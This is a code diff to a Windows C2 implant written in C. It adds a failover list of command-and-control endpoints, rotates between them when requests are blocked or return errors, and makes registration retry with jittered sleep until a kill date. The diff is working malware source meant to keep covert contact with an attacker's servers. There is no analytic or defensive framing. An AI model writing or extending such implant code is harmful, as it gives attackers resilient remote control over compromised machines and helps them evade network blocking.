@@ -50,6 +50,19 @@ static HINTERNET g_hConnect  = NULL;
 static IMPLANT_CONFIG g_Config = { 0 };
 static BOOL g_bUseHTTPS = FALSE;
 
+// Endpoint failover table (comma-separated list in szServerURL)
+#define MAX_C2_ENDPOINTS 8
+
+typedef struct _C2_ENDPOINT {
+    WCHAR         wszHost[256];
+    INTERNET_PORT nPort;
+    BOOL          bHttps;
+} C2_ENDPOINT, *PC2_ENDPOINT;
+
+static C2_ENDPOINT g_Endpoints[MAX_C2_ENDPOINTS];
+static DWORD g_dwEndpointCount = 0;
+static DWORD g_dwCurrentEndpoint = 0;
+
 #ifndef PROFILE_USER_AGENT
 static const CHAR* g_UserAgents[] = {
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
@@ -450,9 +463,40 @@ VOID CollectSysInfo(PCHAR szHostname, PCHAR szUsername, PCHAR szOS,
 }
 
 // =============================================
-// HTTP POST to server
+// Endpoint failover helpers
 // =============================================
-static BOOL HttpPost(PCHAR szPath, PBYTE pBody, DWORD dwBodyLen, PBYTE* ppResponse, DWORD* pdwResponseLen) {
+static BOOL ConnectEndpoint(DWORD dwIndex) {
+    if (dwIndex >= g_dwEndpointCount) return FALSE;
+
+    if (g_hConnect) {
+        WinHttpCloseHandle(g_hConnect);
+        g_hConnect = NULL;
+    }
+
+    g_bUseHTTPS = g_Endpoints[dwIndex].bHttps;
+    g_hConnect = WinHttpConnect(g_hSession, g_Endpoints[dwIndex].wszHost,
+                                g_Endpoints[dwIndex].nPort, 0);
+    if (!g_hConnect) return FALSE;
+
+    g_dwCurrentEndpoint = dwIndex;
+    return TRUE;
+}
+
+// Rotate to the next endpoint; returns FALSE when no alternate is reachable.
+static BOOL TransportFailover(VOID) {
+    if (g_dwEndpointCount < 2) return FALSE;
+
+    for (DWORD i = 1; i < g_dwEndpointCount; i++) {
+        DWORD dwNext = (g_dwCurrentEndpoint + i) % g_dwEndpointCount;
+        if (ConnectEndpoint(dwNext)) return TRUE;
+    }
+    return FALSE;
+}
+
+// =============================================
+// HTTP POST to server (single attempt, current endpoint)
+// =============================================
+static BOOL HttpPostOnce(PCHAR szPath, PBYTE pBody, DWORD dwBodyLen, PBYTE* ppResponse, DWORD* pdwResponseLen) {
 
     HINTERNET hRequest = NULL;
     BOOL bRet = FALSE;
@@ -503,6 +547,16 @@ static BOOL HttpPost(PCHAR szPath, PBYTE pBody, DWORD dwBodyLen, PBYTE* ppRespon
     if (!WinHttpReceiveResponse(hRequest, NULL))
         goto _Done;
 
+    // Non-2xx (CDN error page, blocked request, etc.) counts as a failure
+    // so the caller fails over to the next endpoint.
+    DWORD dwStatus = 0, dwStatusSize = sizeof(dwStatus);
+    if (WinHttpQueryHeaders(hRequest, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+                            WINHTTP_HEADER_NAME_BY_INDEX, &dwStatus, &dwStatusSize,
+                            WINHTTP_NO_HEADER_INDEX)) {
+        if (dwStatus < 200 || dwStatus >= 300)
+            goto _Done;
+    }
+
     // Read response
     DWORD dwTotalRead = 0;
     DWORD dwBufSize = 4096;
@@ -532,39 +586,91 @@ _Done:
 }
 
 // =============================================
-// TransportInit - Setup WinHTTP session
+// HTTP POST with endpoint failover
+// Tries the current endpoint, then rotates through the list.
+// =============================================
+static BOOL HttpPost(PCHAR szPath, PBYTE pBody, DWORD dwBodyLen, PBYTE* ppResponse, DWORD* pdwResponseLen) {
+    if (g_dwEndpointCount == 0) return FALSE;
+
+    for (DWORD attempt = 0; attempt < g_dwEndpointCount; attempt++) {
+        if (g_hConnect && HttpPostOnce(szPath, pBody, dwBodyLen, ppResponse, pdwResponseLen))
+            return TRUE;
+        if (!TransportFailover()) break;
+    }
+    return FALSE;
+}
+
+// =============================================
+// Parse one URL ("https://host:port/path" or "host") into an endpoint
+// =============================================
+static BOOL ParseEndpoint(PCHAR pUrl, PC2_ENDPOINT pEndpoint) {
+    while (*pUrl == ' ' || *pUrl == '\t') pUrl++;
+    if (*pUrl == '\0') return FALSE;
+
+    CHAR szHost[256] = { 0 };
+    INTERNET_PORT nPort = INTERNET_DEFAULT_HTTPS_PORT;
+    BOOL bHttps = TRUE;
+
+    PCHAR pHost = pUrl;
+    if (strncmp(pHost, "https://", 8) == 0) {
+        pHost += 8;
+    } else if (strncmp(pHost, "http://", 7) == 0) {
+        pHost += 7;
+        nPort = INTERNET_DEFAULT_HTTP_PORT;
+        bHttps = FALSE;
+    }
+
+    PCHAR pColon = strchr(pHost, ':');
+    PCHAR pSlash = strchr(pHost, '/');
+    DWORD dwHostLen;
+    if (pColon && (!pSlash || pColon < pSlash)) {
+        dwHostLen = (DWORD)(pColon - pHost);
+        nPort = (INTERNET_PORT)atoi(pColon + 1);
+    } else {
+        dwHostLen = pSlash ? (DWORD)(pSlash - pHost) : (DWORD)strlen(pHost);
+    }
+    if (dwHostLen == 0 || dwHostLen >= sizeof(szHost)) return FALSE;
+    memcpy(szHost, pHost, dwHostLen);
+
+    memset(pEndpoint, 0, sizeof(C2_ENDPOINT));
+    MultiByteToWideChar(CP_UTF8, 0, szHost, -1, pEndpoint->wszHost, 256);
+    pEndpoint->nPort = nPort;
+    pEndpoint->bHttps = bHttps;
+    return TRUE;
+}
+
+// =============================================
+// TransportInit - Setup WinHTTP session + endpoint list
 // =============================================
 BOOL TransportInit(PIMPLANT_CONFIG pConfig) {
     memcpy(&g_Config, pConfig, sizeof(IMPLANT_CONFIG));
 
-    // Parse URL to extract host and port
-    WCHAR wszHost[256] = { 0 };
-    INTERNET_PORT nPort = INTERNET_DEFAULT_HTTPS_PORT;
+    // Parse comma-separated endpoint list (failover order)
+    g_dwEndpointCount = 0;
+    PCHAR pList = g_Config.szServerURL;
+    while (*pList && g_dwEndpointCount < MAX_C2_ENDPOINTS) {
+        PCHAR pComma = strchr(pList, ',');
+        DWORD dwLen = pComma ? (DWORD)(pComma - pList) : (DWORD)strlen(pList);
+        if (dwLen >= sizeof(g_Config.szServerURL)) dwLen = sizeof(g_Config.szServerURL) - 1;
 
-    // Simple URL parse: skip "https://" then extract host:port
-    PCHAR pHost = g_Config.szServerURL;
-    if (strncmp(pHost, "https://", 8) == 0) { pHost += 8; g_bUseHTTPS = TRUE; }
-    else if (strncmp(pHost, "http://", 7) == 0) { pHost += 7; nPort = INTERNET_DEFAULT_HTTP_PORT; g_bUseHTTPS = FALSE; }
+        CHAR szEntry[256] = { 0 };
+        memcpy(szEntry, pList, dwLen);
+        while (dwLen > 0 && (szEntry[dwLen - 1] == ' ' || szEntry[dwLen - 1] == '\t'))
+            szEntry[--dwLen] = '\0';
 
-    CHAR szHost[256] = { 0 };
-    PCHAR pColon = strchr(pHost, ':');
-    if (pColon) {
-        strncpy(szHost, pHost, pColon - pHost);
-        nPort = (INTERNET_PORT)atoi(pColon + 1);
-    } else {
-        PCHAR pSlash = strchr(pHost, '/');
-        if (pSlash) strncpy(szHost, pHost, pSlash - pHost);
-        else strcpy(szHost, pHost);
+        if (ParseEndpoint(szEntry, &g_Endpoints[g_dwEndpointCount]))
+            g_dwEndpointCount++;
+
+        if (!pComma) break;
+        pList = pComma + 1;
     }
-
-    MultiByteToWideChar(CP_UTF8, 0, szHost, -1, wszHost, 256);
+    if (g_dwEndpointCount == 0) return FALSE;
 
     g_hSession = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
                              WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
     if (!g_hSession) return FALSE;
 
-    g_hConnect = WinHttpConnect(g_hSession, wszHost, nPort, 0);
-    if (!g_hConnect) return FALSE;
+    if (!ConnectEndpoint(0)) return FALSE;
 
     return TRUE;
 }
@@ -628,7 +734,10 @@ BOOL TransportRegister(PSESSION pSession) {
     if (!bPostOk) return FALSE;
 
     // 10. Parse response: JSON → base64 → envelope → AES-GCM decrypt → msgpack
-    if (!pResponse || dwResponseLen == 0) return FALSE;
+    if (!pResponse || dwResponseLen == 0) {
+        if (pResponse) HeapFree(GetProcessHeap(), 0, pResponse);
+        return FALSE;
+    }
 
     CHAR szMarker[16]; memcpy(szMarker, g_EncDataMarker, ENC_DATA_MARKER_LEN + 1);
     DecryptString(szMarker, ENC_DATA_MARKER_LEN);
@@ -901,6 +1010,17 @@ static VOID SleepWithJitter(DWORD dwSleepMs, DWORD dwJitterPct) {
 }
 
 // =============================================
+// Kill date check
+// =============================================
+static BOOL KillDateExpired(PCHAR szKillDate) {
+    if (szKillDate[0] == '\0') return FALSE;
+    SYSTEMTIME st; GetSystemTime(&st);
+    CHAR szNow[16];
+    sprintf(szNow, "%04d-%02d-%02d", st.wYear, st.wMonth, st.wDay);
+    return strcmp(szNow, szKillDate) > 0;
+}
+
+// =============================================
 // ImplantMain - Main agent loop
 // =============================================
 VOID ImplantMain(PIMPLANT_CONFIG pConfig) {
@@ -909,9 +1029,13 @@ VOID ImplantMain(PIMPLANT_CONFIG pConfig) {
 
     if (!TransportInit(pConfig)) return;
 
-    if (!TransportRegister(&session)) {
-        TransportCleanup();
-        return;
+    // Register, retrying with jittered sleep across endpoints until reachable
+    while (!TransportRegister(&session)) {
+        if (KillDateExpired(pConfig->szKillDate)) {
+            TransportCleanup();
+            return;
+        }
+        SleepWithJitter(pConfig->dwSleepMs, pConfig->dwJitterPct);
     }
 
     // Results carried between iterations: execute this cycle, send next cycle
@@ -922,12 +1046,7 @@ VOID ImplantMain(PIMPLANT_CONFIG pConfig) {
     while (TRUE) {
 
         // Check kill date
-        if (pConfig->szKillDate[0] != '\0') {
-            SYSTEMTIME st; GetSystemTime(&st);
-            CHAR szNow[16];
-            sprintf(szNow, "%04d-%02d-%02d", st.wYear, st.wMonth, st.wDay);
-            if (strcmp(szNow, pConfig->szKillDate) > 0) break;
-        }
+        if (KillDateExpired(pConfig->szKillDate)) break;
 
         PC2_TASK pTasks = NULL;
         DWORD dwTaskCount = 0;
